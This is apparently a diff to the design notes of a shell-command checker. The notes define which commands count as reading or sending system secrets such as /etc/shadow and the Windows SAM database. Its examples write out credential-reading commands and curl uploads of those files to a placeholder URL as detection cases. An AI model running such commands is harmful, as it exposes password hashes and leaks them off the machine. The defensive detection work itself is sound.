@@ -6401,13 +6401,11 @@ spells them below the variable (`dd of=$X/.bashrc`). A name that is no key
 there (`cd "$X" && cat me/notes.txt`, `src/main.rs`) is no finding.
 
 A key or a credential the system itself keeps (`Windows\System32\config\SAM`,
-`ProgramData\ssh`, `/etc/shadow`) is read below such a folder too, in the
-shells that read a name by its tails of the home directory (PowerShell and cmd
-on any machine; a POSIX shell reads such a word by the name it ends in, and
-does not read these yet): the folder may be the root of the disk, or a folder
-on the way to the secret (`$env:FOO` that is `C:\Windows`), so a tail is the
-secret when it starts with the secret's own names, whole or from two or more
-of them (`Get-Content $x\Windows\System32\config\SAM` and `Get-Content
+`ProgramData\ssh`, `/etc/shadow`) is read below such a folder too: the folder
+may be the root of the disk, or a folder on the way to the secret (`$env:FOO`
+that is `C:\Windows`), so a tail is the secret when it starts with the
+secret's own names, whole or from two or more of them (`Get-Content
+$x\Windows\System32\config\SAM` and `Get-Content
 $env:FOO\System32\config\SAM` are `read_secret`, "reads the Windows account
 database", where `$x\config\SAM`, a name of one part of the three, and
 `$x\Windows\System32`, a tail that stops short of it, are not). The secrets are
@@ -6418,20 +6416,28 @@ machine decide whether it has it: a Windows one on a POSIX machine, or a
 POSIX one on a Windows machine, is no secret. The names are judged as a
 pattern may pick them (without case in a Windows shell), with the dots and
 spaces Windows drops from the end of a name taken off; a secret below the user's own home
-directory is read as one in it, as before. A name after a `cd` to a folder only
+directory is read as one in it, as before. A POSIX word is read by the name it
+ends in before the tails are tried (`cat "$X"/etc/shadow` is `etc/shadow`), so
+`Checker::homed` hands the word on as the secret from the root of the disk
+(`/etc/shadow`, `Resolver::system_secret_rooted`) when its tails name one, and
+the word is read, sent (`curl -T "$X"/etc/shadow URL`) or put to another command
+as that path is: `cat "$X"/etc/shadow`, `cat $X/etc/shadow` and `cat
+"$X/etc/shadow"` are `read_secret`, "reads the system's password hashes", as
+`Get-Content $x/etc/shadow` is, where `cat "$X"/etc/hosts` and `cat $X/shadow`
+(one name of two) stay `safe`. A name after a `cd` to a folder only
 known when it runs is read so too, as the word that spells the folder and then
-the name is, in the same shells (`cd $x; Get-Content Windows\System32\config\SAM`
+the name is, in every shell (`cd $x; Get-Content Windows\System32\config\SAM`
 and `cd %X% && type System32\config\SAM` are `read_secret`, as `Get-Content
 $x\Windows\System32\config\SAM` is; `cd $x; cd sub; Get-Content
 ..\Windows\System32\config\SAM` too, the `..` taking off the name before it,
-and `cd $x; curl.exe -T Windows\System32\config\SAM URL` is `send_secret`):
+`cd "$X" && cat etc/shadow` is `read_secret` and `cd "$X" && curl -T etc/shadow
+URL` is `send_secret`, as is `cd $x; curl.exe -T
+Windows\System32\config\SAM URL`):
 the names of the folder and of the name are one word, and a tail of them that
 starts with the secret's own names is the secret
 (`Resolver::system_secret_from_unknown_folder`, over the paths
 `in_unknown_folders` reads the name as). One name of three (`cd $x; Get-Content
-config\SAM`) and a name that is no secret (`src\main.rs`) stay `safe`. A POSIX
-shell reads neither the word nor the name after a `cd` (`cat "$X"/etc/shadow`,
-`cd "$X" && cat etc/shadow`) this way yet.
+config\SAM`) and a name that is no secret (`src\main.rs`) stay `safe`.
 
 ### Variables the line sets
 
